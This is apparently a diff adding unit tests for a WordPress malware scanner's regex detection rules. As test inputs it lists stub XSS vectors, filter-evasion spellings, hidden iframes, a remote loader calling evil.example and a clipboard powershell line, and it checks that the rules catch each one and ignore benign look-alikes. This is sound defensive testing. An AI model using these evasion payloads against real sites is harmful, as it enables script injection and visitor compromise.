@@ -1,10 +1,38 @@
 import json
 import re
+import time
 import unittest
 
 from ..intel.database_rules import load_database_rules, parse_database_rules
 from .matching import compile_regex
 from .scanner import DEFAULT_RULES_FILE
+
+# A hidden iframe of another host carrying the attributes of a WordPress embed,
+# its secret in a data-src that the browser does not load.
+HIDDEN_COPIED_EMBED = (
+        '<iframe class="wp-embedded-content" sandbox="allow-scripts" '
+        'security="restricted" data-src="https://a.example/#?secret=abc" '
+        'src="https://evil.example/" data-secret="abc" '
+        'style="display:none"></iframe>'
+    )
+
+# A WordPress embed as WordPress hides it until its page has loaded.
+HIDDEN_EMBED = (
+        '<iframe class="wp-embedded-content" sandbox="allow-scripts" '
+        'security="restricted" style="position: absolute; visibility: '
+        'hidden;" src="https://blog.other.example/a/embed/#?secret=abc" '
+        'data-secret="abc"></iframe>'
+    )
+
+# The iframe WordPress prints for an embedded post, as
+# wp_filter_oembed_result() stores it, with the host of the post's site.
+WORDPRESS_EMBED = (
+        '<iframe class="wp-embedded-content" sandbox="allow-scripts" '
+        'security="restricted" style="position: absolute; '
+        'clip: rect(1px, 1px, 1px, 1px);" '
+        'src="https://{host}/post/embed/#?secret=abc" data-secret="abc" '
+        'width="600" height="338"></iframe>'
+    )
 
 
 class TestDefaultRules(unittest.TestCase):
@@ -50,11 +78,16 @@ class TestDefaultRules(unittest.TestCase):
                 self.assertGreaterEqual(rule['version'], 1)
 
     def test_iframe_rules_leave_wordpress_embeds_alone(self):
-        """Every rule looking for iframes excludes WordPress's own embeds."""
+        """
+        Every rule looking for iframes excludes WordPress's own embeds, but
+        the rule for iframes from untrusted hosts, which reports an embed of
+        another host and trusts the site's own.
+        """
         iframe_rules = [
                 rule for rule in self.rules
                 if rule['kind'] == 'regex'
                 and re.search(r'<iframe\b', rule['pattern'])
+                and rule['id'] != 'ishacked-untrusted-iframe'
             ]
         self.assertTrue(iframe_rules)
         for rule in iframe_rules:
@@ -188,6 +221,362 @@ class TestDefaultRules(unittest.TestCase):
                        'https://fast.wistia.net/embed/iframe/e4a27b971d'):
             with self.subTest(source=source):
                 self.assertIsNotNone(frame.search(f'<iframe src="{source}">'))
+
+    def test_inline_script_read_as_a_browser_reads_it(self):
+        """
+        A script tag is reported when a browser runs code from it: src or
+        type inside another attribute does not hide it, nor does code opening
+        with <!--. A tag with a src attribute, or whose first type is
+        application/ld+json, or with no code, is not reported.
+        """
+        inline = self._pattern('ishacked-inline-script')
+        for tag in (
+                    '<script>a()</script>',
+                    '<script><!--\na()\n</script>',
+                    '<script data-src="x">a()</script>',
+                    '<script id="a src=b">a()</script>',
+                    '<script data-type="application/ld+json">a()</script>',
+                    '<script title="type=application/ld+json">a()</script>',
+                    '<script type="text/javascript" '
+                    'type="application/ld+json">a()</script>',
+                    '<script id="a"data-x="1">a()</script>',
+                    '<script/id=x>a()</script>',
+                    '<script id=\\"a\\">a()</script>'
+                ):
+            with self.subTest(tag=tag):
+                self.assertIsNotNone(inline.search(tag))
+        for tag in (
+                    '<script src="x.js">a()</script>',
+                    '<script id="a"src="x">a()</script>',
+                    '<script/src=x>a()</script>',
+                    '<script src=\\"x.js\\">a()</script>',
+                    '<script type="application/ld+json">{}</script>',
+                    '<script type=\\"application\\/ld+json\\">{}</script>',
+                    '<script type="application/ld+json" '
+                    'type="text/javascript">{}</script>',
+                    '<script>\n</script>',
+                    '<script-x>a()</script-x>'
+                ):
+            with self.subTest(tag=tag):
+                self.assertIsNone(inline.search(tag))
+
+    def test_spellings_read_alike_are_reported(self):
+        """
+        Each rule reports the spellings a browser or PHP reads the same way
+        as the one it was written for, and not the look-alikes that do
+        nothing.
+        """
+        cases = {
+                'guardian-gaze-inline-event-xss': (
+                    ['<img src=x onerror=a()>', '<svg/onload="a()">',
+                     '<details open ontoggle="a()">',
+                     '<input autofocus onfocus="a()">',
+                     '<b style="animation:k 1s" onanimationstart="a()">',
+                     '<body onpageshow="a()">',
+                     '<img src=x onerror="$(\'b\');a()">',
+                     '<img src=x onerror="\'\',a()">',
+                     '<img src="x"onerror="a()">',
+                     '<img src=x onerror=\\"a()\\">',
+                     '<link rel=preload onload="this.rel=\'stylesheet\';'
+                     '\'\';a()">'],
+                    ['<link rel="preload" onload="this.onload=null;'
+                     'this.rel=\'stylesheet\'">',
+                     '<link rel="stylesheet" media="print" '
+                     'onload="this.media=\'all\'">',
+                     '<a onclick="a()" href="/">',
+                     '<form><input required oninvalid="a()">',
+                     '<img title="onerror=a()" src=x>',
+                     '<img data-onerror="a()" src=x>']
+                ),
+                'guardian-gaze-javascript-uri-xss': (
+                    ['<a href=javascript:a()>',
+                     '<a href="javascript:void(0) ;a()">',
+                     '<a href="javascript:void(0)//%0aa()">',
+                     '<a href=\'javascript:void(0);"";a()\'>',
+                     '<a href=\'javascript:;"";a()\'>',
+                     '<a href=\\"javascript:a()\\">'],
+                    ['<a href=javascript:void(0)>',
+                     '<a href="javascript:void(0)">',
+                     '<a href="javascript:void(0); ">',
+                     '<a href=\'javascript:;\'>',
+                     '<a href=\\"javascript:void(0)\\">']
+                ),
+                'guardian-gaze-hidden-iframe': (
+                    ['<iframe style="width:0;height:0">',
+                     '<iframe style="width:0em">',
+                     '<iframe style="max-height: 0">',
+                     '<iframe style="width:.0px">',
+                     '<iframe style="width:0e0px">',
+                     '<iframe style="width:+0px">',
+                     '<iframe style="width:-0px">',
+                     '<iframe style="width:0.5px">',
+                     '<iframe style="width:5e-1px">',
+                     '<iframe style="width:1e0px">',
+                     HIDDEN_COPIED_EMBED,
+                     HIDDEN_EMBED.replace(
+                         'class="wp-embedded-content" ', ''
+                     ).replace(
+                         '></iframe>',
+                         ' class/**/="wp-embedded-content"></iframe>'
+                     )],
+                    ['<iframe style="min-width:0">',
+                     '<iframe style="line-height:0">',
+                     '<iframe style="width:0.5em">',
+                     '<iframe style="width:1.5px">',
+                     '<iframe style="width:5e0px">',
+                     '<iframe style="width:2px">',
+                     HIDDEN_EMBED]
+                ),
+                'deep-malware-cleaner-hidden-iframe': (
+                    [HIDDEN_COPIED_EMBED], []
+                ),
+                'deep-malware-cleaner-obfuscated-script': (
+                    ['<script><!--\neval(a)</script>',
+                     '<script>String . fromCharCode(65)</script>'],
+                    []
+                ),
+                'ishacked-obfuscated-script': (
+                    ['String . fromCharCode(65)',
+                     'document . write(atob(a))'],
+                    []
+                ),
+                'kvnbbg-document-write': (['document . write(a)'], []),
+                'pressfence-card-skimmer': (
+                    ['<script>if(a<b){x=cc_number}</script>'],
+                    ['<script>a()</script><p>cc_number</p>']
+                ),
+                'pressfence-meta-refresh': (
+                    ['<meta content="0;url=https://other.example/" '
+                     'http-equiv="refresh">',
+                     '<meta http-equiv="refresh" '
+                     'content="0;https://other.example/">',
+                     '<meta http-equiv="refresh" '
+                     'content="0, //other.example/">'],
+                    ['<meta http-equiv="refresh" '
+                     'content="0;url=https://www.example.test/">',
+                     '<meta http-equiv="refresh" content="0;url=/page">',
+                     '<meta name="description" '
+                     'content="0;https://other.example/">']
+                ),
+                'pressfence-redirect': (
+                    ['location=`https://other.example/`',
+                     'location . replace("https://other.example/")'],
+                    ['location=`https://www.example.test/`',
+                     "location='/page'", "location='\\t/page'",
+                     "location='https:'+host",
+                     "location='https://\\twww.example.test/'"]
+                ),
+                'pressfence-remote-import': (
+                    ['import(`https://other.example/m.js`)'],
+                    ['import(`https://www.clarity.ms/m.js`)']
+                ),
+                'pressfence-script-loader': (
+                    ['s=document.createElement("script");'
+                     's . src=`https://other.example/x.js`'],
+                    ['s=document.createElement("script");'
+                     's.src=`https://www.clarity.ms/x.js`',
+                     's=document.createElement("script");s.src="/x.js"',
+                     's=document.createElement("script");s.src="\\t/x.js"',
+                     's=document.createElement("script");s.src="x.js"',
+                     's=document.createElement("script");'
+                     's.src="https:\\\\\\\\www.clarity.ms/x.js"']
+                ),
+                'kvnbbg-eval-usage': (
+                    ['eval/**/(a)'], ['eval // note (a)', 'eval(/**/)']
+                ),
+                'exploit-scanner-drop-table': (
+                    ['$wpdb->query("DROP/**/TABLE x")'],
+                    ['$wpdb->query("DROP/*!a*/TABLE x")']
+                ),
+                'pressfence-string-timer': (['setTimeout(`a();`)'], []),
+                'pressfence-constructor-call': (
+                    ['[][`constructor`][`constructor`]("a")'], []
+                ),
+                'pressfence-assembled-property-name': (
+                    ['window[`ev`+`al`]'], []
+                ),
+                'pressfence-hex-escaped-script': (
+                    ['[' + '`\\x61`,' * 12 + ']'], []
+                ),
+                'pressfence-clipboard-command': (
+                    ['clipboard . writeText("powershell -c a")'], []
+                ),
+                'pressfence-search-engine-visitors-only': (
+                    ['if(document . referrer.indexOf("google.")>0)'], []
+                ),
+                'pressfence-hidden-link': (
+                    ['<a style="left:-999em" href="/">',
+                     '<div style="text-indent:-200rem"><a href="/">',
+                     '<div style="display:none"><a href="/">',
+                     '<div style="visibility: hidden"><p><a href="/">'],
+                    ['<a style="left:-100%" href="/">',
+                     '<div style="display:block"><a href="/">']
+                ),
+                'pressfence-links-hidden-by-size': (
+                    ['<div style="opacity:0.0"><a href="/">',
+                     '<div style="opacity:.0"><a href="/">',
+                     '<div style="height:0;overflow-y:hidden"><a href="/">',
+                     '<div style="overflow:clip;max-height:0"><a href="/">',
+                     '<div style="width:0;overflow:hidden"><a href="/">',
+                     '<div style="overflow-x:clip;max-width:0"><a href="/">',
+                     '<div style="opacity:+0"><a href="/">',
+                     '<div style="font-size:-0"><a href="/">'],
+                    ['<div style="opacity:0.5"><a href="/">',
+                     '<div style="line-height:0;overflow:hidden">'
+                     '<a href="/">',
+                     '<div style="min-width:0;overflow:hidden"><a href="/">',
+                     '<div style="width:0;overflow-y:hidden"><a href="/">',
+                     '<div style="height:0;overflow-x:hidden"><a href="/">',
+                     '<div style="height:0"><a href="/">']
+                ),
+                'kvnbbg-remote-code-loader': (
+                    ["file_get_contents('https://evil.example/x')",
+                     "file_get_contents("
+                     "'https://api.wordpress.org.evil.example/x')",
+                     "file_get_contents("
+                     "'https://evil.example/x?api.wordpress.org')"],
+                    ["file_get_contents("
+                     "'https://api.wordpress.org/plugins/info/1.2/')",
+                     "wp_remote_get('https://api.wordpress.org:443/x')",
+                     "wp_remote_get('https://api.wordpress.org?a=1')"]
+                ),
+                'ishacked-untrusted-iframe': (
+                    [WORDPRESS_EMBED.format(host='blog.other.example'),
+                     WORDPRESS_EMBED.format(host='blog.other.example')
+                     .replace('src=', 'data-src="https://www.example.test'
+                              '/#?secret=abc" src='),
+                     WORDPRESS_EMBED.format(host='blog.other.example')
+                     .replace('data-secret=', 'src="https://www.example.test'
+                              '/#?secret=abc" data-secret='),
+                     WORDPRESS_EMBED.format(host='blog.other.example')
+                     .replace('<iframe ', '<iframe title="src=\'https://'
+                              'www.example.test/#?secret=abc\'" ')],
+                    [WORDPRESS_EMBED.format(host='www.example.test'),
+                     WORDPRESS_EMBED.format(host='www.example.test:8080'),
+                     WORDPRESS_EMBED.format(host='www.example.test')
+                     .replace('"', '\\"').replace('/', '\\/')]
+                ),
+                'pressfence-iframe-css-function': (
+                    ['<iframe style="width:calc(100% - 100%)">',
+                     '<iframe style="max-width: min(0px, 5px)">',
+                     '<iframe style="height:-webkit-calc(0px)">',
+                     '<iframe style="width:CLAMP(0px,1px,2px)">',
+                     '<iframe style="--a:0px;width:var(--a)">',
+                     '<iframe style="width:round(0.4px, 1px)">',
+                     '<iframe style="width:mod(5px, 5px)">',
+                     '<iframe style="width:rem(5px, 5px)">',
+                     '<iframe style="width:abs(0px)">',
+                     '<iframe style="width:hypot(0px)">'],
+                    ['<iframe style="grid-template-columns:minmax(1px,2px)">',
+                     '<div style="width:calc(0px)">',
+                     '<iframe title="calc(0px)" style="width:5px">',
+                     '<iframe style="width:sign(0px)">',
+                     '<iframe style="--a:0px;width:5px">']
+                ),
+                'pressfence-unicode-escaped-letters': (
+                    ['\\u{68}\\u{69}\\u{74}\\u{6e}\\u{6f}\\u{77}'],
+                    ['\\u{68}\\u{69}\\u{74}\\u{6e}\\u{6f}']
+                ),
+            }
+        for identifier, (reported, ignored) in cases.items():
+            pattern = self._pattern(identifier)
+            for text in reported:
+                with self.subTest(rule=identifier, text=text):
+                    self.assertIsNotNone(pattern.search(text))
+            for text in ignored:
+                with self.subTest(rule=identifier, text=text):
+                    self.assertIsNone(pattern.search(text))
+
+    def test_tagged_calls_reported_but_not_markdown(self):
+        """
+        A JavaScript function called with a string in backticks instead of
+        parentheses, as setTimeout`code`, is reported; the function's name
+        written as code in Markdown, between backticks, is not.
+        """
+        cases = {
+                'pressfence-string-timer': (
+                    ['setTimeout`a();`', 'x=window.setTimeout`a();`',
+                     'setInterval`a()`', 'self . setTimeout`a();`'],
+                    ['Use `setTimeout` (with a function);',
+                     '`window.setTimeout` (x=1)']
+                ),
+                'pressfence-new-function': (
+                    ['Function`a()```', 'new Function`a()`'],
+                    ['the `Function` constructor']
+                ),
+                'kvnbbg-document-write': (
+                    ['document.write`<b>`'], ['`document.write` is old']
+                ),
+                'pressfence-redirect': (
+                    ['location.replace`https://other.example/`',
+                     'window.location.assign`https://other.example/`'],
+                    []
+                ),
+                'ishacked-obfuscated-script': (
+                    ['atob`QQ==`'], ['The `atob` function decodes `QQ==`.']
+                ),
+                'deep-malware-cleaner-eval-decoded': (
+                    ['eval(atob`QQ==`)', 'eval(unescape`%41`)'], []
+                ),
+                'deep-malware-cleaner-obfuscated-script': (
+                    ['<script>unescape`%41`</script>',
+                     '<script>atob`QQ==`</script>'],
+                    ['<script>eval`a`</script>']
+                ),
+                'pressfence-xor-decoding': (
+                    ['String.fromCharCode`${x^k}`', 's.charCodeAt`0` ^ k'],
+                    ['`String.fromCharCode` and the ^ operator']
+                ),
+                'pressfence-clipboard-command': (
+                    ['navigator.clipboard.writeText`powershell -c a`'],
+                    ['`navigator.clipboard.writeText` with powershell']
+                ),
+                'pressfence-constructor-call': (
+                    ['[]["constructor"]["constructor"]`a```'],
+                    ['the `["constructor"]` key']
+                ),
+            }
+        for identifier, (reported, ignored) in cases.items():
+            pattern = self._pattern(identifier)
+            for text in reported:
+                with self.subTest(rule=identifier, text=text):
+                    self.assertIsNotNone(pattern.search(text))
+            for text in ignored:
+                with self.subTest(rule=identifier, text=text):
+                    self.assertIsNone(pattern.search(text))
+
+    def test_objects_before_a_tagged_call_read_in_linear_time(self):
+        """
+        A line of 10,000 words each followed by //, as base64 data holds
+        them, then atob, takes the rule for atob well under a second, not
+        the seconds of reading a comment from each word to the line's end.
+        """
+        text = 'a// ' * 10000 + 'atob'
+        start = time.process_time()
+        self._pattern('ishacked-obfuscated-script').search(text)
+        self.assertLess(time.process_time() - start, 1)
+
+    def test_tag_attributes_read_in_linear_time(self):
+        """
+        A tag of 24 attributes quoted with \\" as in JSON, which none of
+        the rules reading attributes matches, takes each of them well under
+        a second, not the seconds of trying both ways to end each value,
+        which double with every attribute.
+        """
+        attributes = ' '.join(f'a{n}=\\"x\\"' for n in range(24))
+        for identifier, text in (
+                    ('ishacked-inline-script',
+                     f'<script {attributes} src=\\"y\\">x'),
+                    ('guardian-gaze-inline-event-xss',
+                     f'<img {attributes} title=\\"onerror=a()\\">'),
+                    ('ishacked-untrusted-iframe',
+                     f'<iframe {attributes} src=\\"https:\\/\\/'
+                     'www.youtube.com\\/embed\\/x\\">')
+                ):
+            with self.subTest(rule=identifier):
+                start = time.process_time()
+                self.assertIsNone(self._pattern(identifier).search(text))
+                self.assertLess(time.process_time() - start, 1)
 
     def test_description_is_optional(self):
         """A rule without a description loads, as the validator allows."""
